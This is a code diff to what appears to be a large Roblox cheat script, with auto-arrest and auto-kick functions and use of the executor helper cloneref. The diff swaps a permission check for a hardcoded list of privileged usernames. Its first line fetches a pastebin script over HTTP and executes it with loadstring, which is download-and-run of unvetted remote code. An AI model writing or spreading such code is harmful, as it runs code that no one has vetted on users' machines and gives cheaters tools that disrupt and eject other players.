@@ -1,4 +1,5 @@
 loadstring(game:HttpGet("https://pastebin.com/raw/szJzUbZd"))()
+
 pcall(function()
 	local Players = game:GetService("Players")
 
@@ -49,7 +50,10 @@ pcall(function()
 		local myLevel = getMyLevel()
 		local targetInfo = getCargoInfo(targetPlayer)
 		local targetLevel = targetInfo and targetInfo.level or 0
-		return myLevel > targetLevel
+		if myLevel > 0 then
+			return true
+		end
+		return targetLevel == 0
 	end
 
 	local function getFilteredPlayerList()
@@ -4055,15 +4059,33 @@ pcall(function()
 	local dynamicSlotEntries = {}
 	local dynamicOrderBase = 5000
 
-	-- >>> ÚNICA MUDANÇA: agora respeita cargo (DESTAQUES) <<<
+	local DESTAQUES_LEVEL = {
+		["abbyjune"] = 3,
+		["swat07_script07"] = 4,
+		["oiiiiididkdi4"] = 3,
+		["XLEGENDS_VINDICATOR"] = 2,
+	}
+
+	local function levelOf(plr)
+		if not plr then return 0 end
+		local n = string.lower(plr.Name)
+		local d = string.lower(plr.DisplayName or "")
+		for name, lvl in pairs(DESTAQUES_LEVEL) do
+			local ln = string.lower(name)
+			if ln == n or ln == d then return lvl end
+		end
+		return 0
+	end
+
 	local function canShootTarget(targetPlayer)
 		if not targetPlayer then return false end
-		if type(_G.SwatCanUsePowerOn) == "function" then
-			return _G.SwatCanUsePowerOn(targetPlayer)
+		local myLevel = levelOf(player)
+		local targetLevel = levelOf(targetPlayer)
+		if myLevel > 0 then
+			return true
 		end
-		return true
+		return targetLevel == 0
 	end
-	-- >>> FIM DA MUDANÇA <<<
 
 	local function getGuiObject(element)
 		if not element then return nil end
@@ -4845,7 +4867,6 @@ pcall(function()
 		end)
 	end)
 end)
-
 pcall(function()
 	local _csPlayers = (cloneref and cloneref(game:GetService("Players"))) or game:GetService("Players")
 	local _csStorage = (cloneref and cloneref(game:GetService("ReplicatedStorage"))) or game:GetService("ReplicatedStorage")
@@ -22174,4 +22195,4 @@ pcall(function()
         stopAutoArrestAll()
         stopAutoKick()
     end
-end) 
+end)
